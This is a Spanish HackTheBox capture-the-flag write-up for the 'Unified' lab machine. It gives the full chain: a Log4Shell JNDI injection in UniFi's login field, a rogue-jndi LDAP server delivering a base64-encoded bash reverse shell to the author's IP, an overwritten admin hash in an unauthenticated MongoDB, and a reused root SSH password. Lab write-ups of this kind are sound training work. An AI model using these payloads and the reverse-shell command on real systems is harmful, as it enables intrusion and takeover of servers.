@@ -1,0 +1,495 @@
+---
+titulo: "Unified"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Linux
+fecha: 2026-12-22
+tecnicas:
+  - Escaneo de puertos
+  - Log4Shell
+  - Shell inversa
+  - MongoDB
+  - Reutilización de contraseñas
+  - SSH
+resumen: "Máquina Linux con UniFi Network 6.4.54, vulnerable a Log4Shell en el login. Un servidor LDAP malicioso da una shell, la base de datos MongoDB local no pide contraseña y deja cambiar la del administrador del panel, y el panel guarda en claro la contraseña SSH de root."
+serie:
+  nombre: Starting Point
+  tier: 2
+borrador: true
+---
+
+Máquina del Tier 2 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Unified, de la conexión a la flag de root"
+  pasos={[
+    { titulo: 'nmap -p-', detalle: 'UniFi Network 6.4.54 en el 8443 (y SSH en el 22)' },
+    { titulo: 'Log4Shell', detalle: 'Una cadena JNDI en el campo remember del login; tcpdump confirma la llamada LDAP' },
+    { titulo: 'rogue-jndi', detalle: 'Servidor LDAP malicioso que devuelve una shell inversa como unifi' },
+    { titulo: 'MongoDB abierto', detalle: 'Cambio el hash del administrador de UniFi en la base ace' },
+    { titulo: 'Panel → SSH root', detalle: 'La contraseña SSH de los dispositivos es también la de root', meta: true },
+  ]}
+/>
+
+> La IP `10.129.24.87` es la que tenía la máquina en mi sesión; a ti te saldrá otra. También uso mi IP de
+> VPN `10.10.15.236`: la tuya será distinta.
+
+## Reconocimiento
+
+Esta máquina tiene servicios en puertos poco habituales, y nmap, sin `-p`, solo mira los 1000 puertos más
+comunes. Así que hago dos pasadas. La primera, rápida, busca qué puertos están abiertos entre los 65 535:
+
+<Cmd c="nmap -p- 10.129.24.87 --min-rate 1000" notas={{ "-": "Todos los puertos, del 1 al 65535.", "10.129.24.87": "IP de la máquina objetivo.", "1000": "Paquetes por segundo como mínimo, para que el escaneo completo no tarde demasiado." }} />
+
+```text
+Not shown: 65529 closed tcp ports (conn-refused)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+6789/tcp open  ibm-db2-admin
+8080/tcp open  http-proxy
+8443/tcp open  https-alt
+8843/tcp open  unknown
+8880/tcp open  cddbp-alt
+
+Nmap done: 1 IP address (1 host up) scanned in 3.68 seconds
+```
+
+Los nombres de la columna SERVICE no son fiables: en este primer escaneo nmap solo los adivina por el número
+de puerto.
+
+<Pista titulo="Tarea 1 · ¿Cuáles son los cuatro primeros puertos abiertos?">
+  **22, 6789, 8080 y 8443** (respuesta en HTB: 22,6789,8080,8443).
+</Pista>
+
+La segunda pasada detecta versiones y lanza los scripts por defecto, pero solo sobre esos seis puertos. Son
+las partes lentas del escaneo, y aplicarlas a 65 535 puertos cerrados sería perder el tiempo:
+
+<Cmd c="nmap -sC -sV -p 22,6789,8080,8443,8843,8880 10.129.24.87 --min-rate 1000" notas={{ "22,6789,8080,8443,8843,8880": "Los puertos abiertos del primer escaneo.", "10.129.24.87": "IP de la máquina objetivo.", "1000": "Paquetes por segundo como mínimo." }} />
+
+```text
+PORT     STATE SERVICE         VERSION
+22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+6789/tcp open  ibm-db2-admin?
+8080/tcp open  http            Apache Tomcat (language: en)
+|_http-open-proxy: Proxy might be redirecting requests
+|_http-title: Did not follow redirect to https://10.129.24.87:8443/manage
+8443/tcp open  ssl/nagios-nsca Nagios NSCA
+| ssl-cert: Subject: commonName=UniFi/organizationName=Ubiquiti Inc./stateOrProvinceName=New York/countryName=US
+| Subject Alternative Name: DNS:UniFi
+| Not valid before: 2021-12-30T21:37:24
+|_Not valid after:  2024-04-03T21:37:24
+| http-title: UniFi Network
+|_Requested resource was /manage/account/login?redirect=%2Fmanage
+8843/tcp open  ssl/http        Apache Tomcat (language: en)
+|_http-title: HTTP Status 400 \xE2\x80\x93 Bad Request
+8880/tcp open  http            Apache Tomcat (language: en)
+|_http-title: HTTP Status 400 \xE2\x80\x93 Bad Request
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Nmap done: 1 IP address (1 host up) scanned in 172.46 seconds
+```
+
+En el 8443, la columna VERSION dice `Nagios NSCA`, pero el certificado (`commonName=UniFi`,
+`Ubiquiti Inc.`) y el título de la página dicen **UniFi Network**. Cuando no coinciden, me fío más de lo
+que devuelve el propio servicio. El 8080 también redirige al 8443, y el resto de puertos web son Apache
+Tomcat, es decir, Java.
+
+## Enumeración
+
+### UniFi Network en el navegador
+
+Abro `https://10.129.24.87:8443` en Firefox y acepto el aviso de certificado (es autofirmado). Me lleva a
+`/manage/account/login`, una pantalla de login con el logo de UniFi y, debajo, la versión: **6.4.54**.
+
+UniFi Network es la aplicación de Ubiquiti para gestionar sus dispositivos de red (puntos de acceso,
+switches…).
+
+<Pista titulo="Tarea 2 · ¿Cuál es el título del software que corre en el puerto 8443?">
+  **UniFi Network**.
+</Pista>
+
+<Pista titulo="Tarea 3 · ¿Qué versión del software está en marcha?">
+  **6.4.54**.
+</Pista>
+
+### Buscar una vulnerabilidad
+
+Con nombre y versión, toca buscar vulnerabilidades públicas. La primera búsqueda me devolvió dos CVE de 2026,
+pero no servían: el número tras `CVE-` es el año, y una vulnerabilidad de este año no suele afectar a una
+versión de finales de 2021; además, ninguno daba ejecución de código. Siempre hay que comprobar **qué
+versiones afecta** un CVE antes de darlo por bueno.
+
+Las fechas del certificado (diciembre de 2021) y el hecho de que todo sea Java apuntan a
+**Log4Shell**, la vulnerabilidad de la librería de logs Log4j publicada ese mismo mes y que afecta a
+UniFi Network 6.4.54.
+
+Log4j interpreta expresiones `${...}` dentro de los mensajes que escribe en el log. Una de ellas,
+`${jndi:ldap://servidor/algo}`, hace que Java use **JNDI** para conectarse a ese servidor **LDAP** y cargar
+el objeto que le devuelva. Si el servidor es del atacante, ese objeto puede ejecutar código en la víctima.
+La receta, por tanto, es meter la cadena en cualquier dato que la aplicación vaya a registrar.
+
+<Pista titulo="Tarea 4 · ¿Cuál es el CVE de la vulnerabilidad identificada?">
+  **CVE-2021-44228**.
+</Pista>
+
+<Pista titulo="Tarea 5 · ¿Qué protocolo usa JNDI en la inyección?">
+  **LDAP**: es lo que va justo después de `jndi:` en la cadena.
+</Pista>
+
+### La petición de login
+
+Con Burp Suite como proxy de Firefox, intento entrar con un usuario y una contraseña cualquiera y marco
+*Remember me*. Burp captura un `POST /api/login` con un cuerpo JSON:
+
+```text
+{"username":"admin","password":"admin","remember":true,"strict":true}
+```
+
+```text
+HTTP/1.1 400
+{"meta":{"rc":"error","msg":"api.err.Invalid"},"data":[]}
+```
+
+El candidato para la inyección es **`remember`**, el campo que viene de la casilla *Remember me*. Mando la
+petición al Repeater para modificarla y reenviarla sin tocar el navegador.
+
+### Comprobar que es vulnerable
+
+Antes de lanzar nada necesito saber cómo veré si funciona. Si la inyección va bien, la víctima intentará
+conectarse a mi IP por LDAP, así que escucho en mi interfaz de la VPN el puerto de LDAP:
+
+<Cmd c="sudo tcpdump -i tun0 port 389" notas={{ "tun0": "Interfaz de la VPN de HackTheBox.", "port": "Filtro: solo paquetes que van o vienen de ese puerto.", "389": "Puerto por defecto de LDAP." }} />
+
+En el Repeater cambio `remember` por la cadena JNDI apuntando a mi IP. Ahora es un texto, así que va entre
+comillas dobles:
+
+```text
+{"username":"admin","password":"admin","remember":"${jndi:ldap://10.10.15.236/prueba}","strict":true}
+```
+
+```text
+HTTP/1.1 400
+{"meta":{"rc":"error","msg":"api.err.InvalidPayload"},"data":[]}
+```
+
+El mensaje de error cambia (de `api.err.Invalid` a `api.err.InvalidPayload`), pero eso no prueba nada. La
+prueba está en tcpdump:
+
+```text
+listening on tun0, link-type RAW (Raw IP), snapshot length 262144 bytes
+14:47:11.852462 IP 10.129.24.87.43690 > 10.10.15.236.ldap: Flags [S], seq 3859368348, win 64240, options [mss 1362,sackOK,TS val 278896020 ecr 0,nop,wscale 7], length 0
+14:47:11.852491 IP 10.10.15.236.ldap > 10.129.24.87.43690: Flags [R.], seq 0, ack 3859368349, win 0, length 0
+```
+
+La víctima me envía un **SYN** al puerto LDAP: UniFi ha evaluado la cadena e intenta conectarse a mí. Mi
+máquina le contesta con un **RST** porque en el 389 no hay nada escuchando. Es vulnerable.
+
+<Pista titulo="Tarea 6 · ¿Qué herramienta usamos para interceptar el tráfico y ver que el ataque funcionó?">
+  **tcpdump**.
+</Pista>
+
+<Pista titulo="Tarea 7 · ¿En qué puerto tenemos que inspeccionar el tráfico interceptado?">
+  **389**, el de LDAP.
+</Pista>
+
+## Acceso inicial
+
+### Un servidor LDAP malicioso: rogue-jndi
+
+Para que la conexión no muera con un RST necesito un servidor LDAP que conteste con un objeto Java que
+ejecute lo que yo quiera. No hace falta programarlo: **rogue-jndi**, de Veracode, hace justo eso. Lo clono
+y lo compilo con Maven (Pwnbox ya trae Maven 3.9.9 y Java 25):
+
+<Cmd c="git clone https://github.com/veracode-research/rogue-jndi" notas={{ "https://github.com/veracode-research/rogue-jndi": "Repositorio de rogue-jndi en GitHub." }} />
+
+<Cmd c="cd rogue-jndi" notas={{ "rogue-jndi": "Carpeta que ha creado git clone." }} />
+
+<Cmd c="mvn package" notas={{ "package": "Fase que compila el proyecto y lo empaqueta en un JAR." }} />
+
+```text
+[INFO] Replacing /home/yconfi/rogue-jndi/target/RogueJndi-1.1.jar with /home/yconfi/rogue-jndi/target/RogueJndi-1.1-shaded.jar
+[INFO] BUILD SUCCESS
+[INFO] Total time:  15.388 s
+```
+
+Según su README, las opciones importantes son `--command` (lo que ejecutará la víctima) y `--hostname` (mi
+IP). Su LDAP escucha en el **1389**, no en el 389, y sirve el payload en varias rutas; uso `o=tomcat`, que
+aprovecha clases de Tomcat, el servidor sobre el que corre UniFi.
+
+### La shell inversa, en base64
+
+rogue-jndi hace que Java ejecute el comando sin pasar por una shell: lo trocea por los espacios y no entiende
+`>`, `&` ni `|`. Una shell inversa normal llegaría rota. El truco tiene dos partes. Primero, codifico la
+shell inversa en base64, para que no lleve caracteres especiales:
+
+<Cmd c="echo 'bash -c bash -i >&/dev/tcp/10.10.15.236/4444 0>&1' | base64" notas={{ "'bash -c bash -i >&/dev/tcp/10.10.15.236/4444 0>&1'": "Shell inversa: bash interactivo con la entrada y la salida conectadas a mi IP, puerto 4444." }} />
+
+```text
+YmFzaCAtYyBiYXNoIC1pID4mL2Rldi90Y3AvMTAuMTAuMTUuMjM2LzQ0NDQgMD4mMQo=
+```
+
+Segundo, la meto en un comando sin espacios gracias a la expansión de llaves de bash (`{a,b}` se convierte
+en `a b`): `bash -c {echo,BASE64}|{base64,-d}|{bash,-i}` hace `echo BASE64`, lo descodifica y se lo pasa a
+`bash -i`.
+
+### Explotación
+
+Tres piezas, en este orden. En una terminal, netcat esperando la shell:
+
+<Cmd c="nc -lvnp 4444" notas={{ "4444": "Puerto que puse en la shell inversa." }} />
+
+En otra, rogue-jndi con el comando:
+
+<Cmd c={`java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,YmFzaCAtYyBiYXNoIC1pID4mL2Rldi90Y3AvMTAuMTAuMTUuMjM2LzQ0NDQgMD4mMQo=}|{base64,-d}|{bash,-i}" --hostname "10.10.15.236"`} notas={{ "target/RogueJndi-1.1.jar": "JAR que generó mvn package.", "--command": "Opción de rogue-jndi: comando que ejecutará la víctima.", "\"bash -c {echo,YmFzaCAtYyBiYXNoIC1pID4mL2Rldi90Y3AvMTAuMTAuMTUuMjM2LzQ0NDQgMD4mMQo=}|{base64,-d}|{bash,-i}\"": "Descodifica la shell inversa y se la pasa a bash.", "--hostname": "Opción de rogue-jndi: mi IP, a la que se conectará la víctima.", "\"10.10.15.236\"": "Mi IP de VPN." }} />
+
+```text
+Starting HTTP server on 0.0.0.0:8000
+Starting LDAP server on 0.0.0.0:1389
+Mapping ldap://10.10.15.236:1389/ to artsploit.controllers.RemoteReference
+Mapping ldap://10.10.15.236:1389/o=reference to artsploit.controllers.RemoteReference
+Mapping ldap://10.10.15.236:1389/o=tomcat to artsploit.controllers.Tomcat
+...
+```
+
+Y en el Repeater, la cadena JNDI con el puerto 1389 y la ruta `o=tomcat`:
+
+```text
+{"username":"admin","password":"admin","remember":"${jndi:ldap://10.10.15.236:1389/o=tomcat}","strict":true}
+```
+
+En mi primer intento se me olvidó el final (`,"strict":true}`): sin la llave de cierre el JSON no es válido
+y el servidor responde `500 Internal Server Error`. Con el JSON completo, rogue-jndi avisa de que ha enviado
+el payload:
+
+```text
+Sending LDAP ResourceRef result for o=tomcat with javax.el.ELProcessor payload
+```
+
+Y netcat recibe la conexión:
+
+```text
+Listening on 0.0.0.0 4444
+Connection received on 10.129.24.87 36400
+```
+
+### Dentro como unifi
+
+La shell no tiene prompt, pero responde:
+
+<Cmd c="whoami" />
+
+```text
+unifi
+```
+
+<Cmd c="id" />
+
+```text
+uid=999(unifi) gid=999(unifi) groups=999(unifi)
+```
+
+Soy **unifi**, el usuario de servicio que ejecuta la aplicación (un uid por debajo de 1000 suele ser una
+cuenta de sistema). Mejoro la shell con `script`, que la abre dentro de una pseudoterminal (TTY):
+
+<Cmd c="script /dev/null -c bash" notas={{ "/dev/null": "No guardo la sesión en ningún fichero.", "bash": "Shell que se abre dentro de la pseudoterminal." }} />
+
+```text
+Script started, file is /dev/null
+unifi@unified:/usr/lib/unifi$
+```
+
+### La flag de usuario
+
+<Cmd c="ls /home" />
+
+```text
+michael
+```
+
+Al principio escribí `cd michael` y `cd /michael`, que fallan: la primera es una ruta relativa (busca
+`michael` dentro de `/usr/lib/unifi`) y la segunda parte de la raíz. La ruta absoluta es `/home/michael`:
+
+<Cmd c="ls -la /home/michael" notas={{ "/home/michael": "Directorio personal del único usuario de /home." }} />
+
+```text
+drwxr-xr-x 3 1000 1000 4096 Jan  2  2022 .
+lrwxrwxrwx 1 1000 1000    9 Dec 31  2021 .bash_history -> /dev/null
+-rw-r--r-- 1 1000 1000  220 Dec 30  2021 .bash_logout
+-rw-r--r-- 1 1000 1000 3771 Dec 30  2021 .bashrc
+-rw-r--r-- 1 1000 1000  807 Dec 30  2021 .profile
+drwx------ 2 1000 1000 4096 Jan  2  2022 .ssh
+-rw-r--r-- 1 root 1000   33 Dec 30  2021 user.txt
+```
+
+`user.txt` tiene permisos `-rw-r--r--`: la última `r` deja que cualquier usuario lo lea.
+
+<Cmd c="cat /home/michael/user.txt" notas={{ "/home/michael/user.txt": "Flag de usuario." }} />
+
+<Pista titulo="Flag de usuario · Envía la flag que está en el directorio personal de michael">
+  Está en `/home/michael/user.txt`.
+</Pista>
+
+## Escalada de privilegios
+
+### MongoDB, solo en local
+
+UniFi guarda sus datos en MongoDB. Miro con qué opciones se lanzó:
+
+<Cmd c="ps aux | grep mongo" notas={{ "aux": "Opciones BSD: todos los procesos del sistema, en formato de usuario.", "mongo": "Me quedo con las líneas que mencionan mongo." }} />
+
+```text
+unifi         67  0.2  4.2 1099648 85660 ?       Sl   19:26   0:06 bin/mongod --dbpath /usr/lib/unifi/data/db --port 27117 --unixSocketPrefix /usr/lib/unifi/run --logRotate reopen --logappend --logpath /usr/lib/unifi/logs/mongod.log --pidfilepath /usr/lib/unifi/run/mongod.pid --bind_ip 127.0.0.1
+```
+
+Escucha en el puerto **27117** y solo en **127.0.0.1**: por eso no salía en nmap. Desde fuera es invisible,
+pero yo ya estoy dentro de la máquina.
+
+<Pista titulo="Tarea 9 · ¿En qué puerto corre el servicio de MongoDB?">
+  **27117**.
+</Pista>
+
+### Una base de datos sin contraseña
+
+Me conecto con el cliente que trae la máquina:
+
+<Cmd c="mongo --port 27117" notas={{ "27117": "Puerto de la instancia de MongoDB de UniFi." }} />
+
+```text
+MongoDB shell version v3.6.3
+connecting to: mongodb://127.0.0.1:27117/
+MongoDB server version: 3.6.3
+...
+** WARNING: Access control is not enabled for the database.
+**          Read and write access to data and configuration is unrestricted.
+>
+```
+
+El aviso lo dice todo: **no hay autenticación**, y cualquiera que llegue al puerto puede leer y escribir.
+Listo las bases de datos:
+
+```text
+> show dbs
+ace       0.002GB
+ace_stat  0.000GB
+admin     0.000GB
+config    0.000GB
+local     0.000GB
+```
+
+`admin`, `config` y `local` vienen con cualquier MongoDB. La de UniFi es **ace** (`ace_stat` guarda
+estadísticas).
+
+<Pista titulo="Tarea 10 · ¿Cuál es el nombre por defecto de la base de datos de las aplicaciones UniFi?">
+  **ace**.
+</Pista>
+
+```text
+> use ace
+switched to db ace
+> show collections
+account
+admin
+alarm
+...
+```
+
+Entre muchas colecciones está **admin** (no confundir con la base de datos `admin` de MongoDB). Con
+`find()` veo sus documentos:
+
+```text
+> db.admin.find().pretty()
+{
+	"_id" : ObjectId("61ce278f46e0fb0012d47ee4"),
+	"name" : "administrator",
+	"email" : "administrator@unified.htb",
+	"x_shadow" : "$6$Ry6Vdbse$8enMR5Znxoo.WfCMd/Xk65GwuQEPx1M.QP8/qHiQV0PvUc3uHuonK4WcTQFN1CRk3GwQaquyVwCVq8iQgPTt4.",
+	...
+}
+{ "_id" : ObjectId("61ce4a63fbce5e00116f424f"), "email" : "michael@unified.htb", "name" : "michael", "x_shadow" : "$6$spHwHYVF$...", ... }
+{ "_id" : ObjectId("61ce4ce8fbce5e00116f4251"), "email" : "seamus@unified.htb", "name" : "Seamus", "x_shadow" : "$6$NT.hcX..$...", ... }
+{ "_id" : ObjectId("61ce4d27fbce5e00116f4252"), "email" : "warren@unified.htb", "name" : "warren", "x_shadow" : "$6$DDOzp/8g$...", ... }
+{ "_id" : ObjectId("61ce4d51fbce5e00116f4253"), "email" : "james@unfiied.htb", "name" : "james", "x_shadow" : "$6$ON/tM.23$...", ... }
+```
+
+Cinco administradores. `x_shadow` empieza por `$6$`, igual que en `/etc/shadow`: es **SHA-512 crypt**
+(`$6$`, la sal y el hash), un formato lento a propósito para que crackearlo cueste mucho.
+
+<Pista titulo="Tarea 11 · ¿Qué función usamos para enumerar los usuarios de la base de datos en MongoDB?">
+  **db.admin.find()**.
+</Pista>
+
+### Cambiar la contraseña del administrador
+
+Tengo dos caminos: crackear el hash de `administrator`, que con SHA-512 puede llevar horas o no salir nunca,
+o aprovechar que puedo **escribir** en la base de datos y sustituirlo por uno mío. Elijo lo segundo.
+
+Genero en mi máquina el hash SHA-512 de una contraseña que conozco (usé literalmente la del ejemplo, con
+ñ incluida):
+
+<Cmd c="mkpasswd -m sha-512 TuContraseña123" notas={{ "sha-512": "SHA-512 crypt, el formato $6$ de x_shadow.", "TuContraseña123": "Contraseña nueva para administrator." }} />
+
+```text
+$6$gpwLzsSn.LvBOOTf$h9TOwYjAIGaerBvNu43FR/lq2mBHpgQn24YN9yKhzHqOOimM2tKv9QxvhYHD.oHsx2AOwHBNEYe0Jch3RqjHS/
+```
+
+Y con `update()` lo pongo en el `x_shadow` del documento de `administrator`, buscándolo por su `_id`:
+
+```text
+> db.admin.update({"_id":ObjectId("61ce278f46e0fb0012d47ee4")},{$set:{"x_shadow":"$6$gpwLzsSn.LvBOOTf$h9TOwYjAIGaerBvNu43FR/lq2mBHpgQn24YN9yKhzHqOOimM2tKv9QxvhYHD.oHsx2AOwHBNEYe0Jch3RqjHS/"}})
+WriteResult({ "nMatched" : 1, "nUpserted" : 0, "nModified" : 1 })
+```
+
+En una auditoría real esto sería destructivo (el administrador se queda fuera); ahí habría que pedir permiso
+o crear un administrador nuevo con `insert()`. En el laboratorio no hay problema.
+
+<Pista titulo="Tarea 12 · ¿Qué función usamos para actualizar los usuarios de la base de datos en MongoDB?">
+  **db.admin.update()**.
+</Pista>
+
+### La contraseña de root, en el panel
+
+Entro en `https://10.129.24.87:8443` como `administrator` con la contraseña nueva (la primera vez escribí
+`admin` y falló: el usuario se llama `administrator`). En **Settings → Site**, la sección **Device
+Authentication** tiene la autenticación SSH que UniFi usa para entrar en los dispositivos de red: usuario
+**root** y la contraseña **NotACrackablePassword4U2022**, a la vista de cualquier administrador del sitio.
+
+<Pista titulo="Tarea 13 · ¿Cuál es la contraseña del usuario root?">
+  **NotACrackablePassword4U2022**.
+</Pista>
+
+### SSH como root
+
+Si el administrador reutilizó esa contraseña para el root del propio servidor… El 22 estaba abierto desde
+el primer escaneo:
+
+<Cmd c="ssh root@10.129.24.87" notas={{ "root@10.129.24.87": "Usuario root en la máquina objetivo." }} />
+
+```text
+root@10.129.24.87's password:
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-77-generic x86_64)
+
+root@unified:~#
+```
+
+Soy **root**.
+
+<Pista titulo="Flag de root · Envía la flag que está en el directorio personal de root">
+  Está en el directorio personal de root, `/root`.
+</Pista>
+
+## Lecciones aprendidas
+
+- **Qué fallé:** al buscar el CVE me fié de dos resultados de 2026 que no afectaban a esta versión. En el
+  Repeater dejé el JSON sin cerrar y recibí un error 500. Dentro de la máquina usé rutas relativas para
+  llegar a `/home/michael`, y en el panel escribí `admin` en lugar de `administrator`.
+- **Lo que enseña la máquina:** un solo campo de un formulario basta para explotar Log4Shell si la
+  aplicación lo registra con una versión vulnerable de Log4j. Después, los fallos se encadenan: una base de
+  datos que solo escucha en local pero no pide contraseña, un panel que muestra en claro las credenciales
+  SSH de los dispositivos y una contraseña reutilizada para root.
+- **Qué haré la próxima vez:** escanear siempre todos los puertos (`-p-`), comprobar las versiones
+  afectadas de cada CVE, confirmar una inyección a ciegas con tcpdump antes de montar el exploit, revisar
+  los servicios que solo escuchan en local (`ps aux`) al conseguir una shell y probar las contraseñas que
+  encuentre en otros servicios, como SSH.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
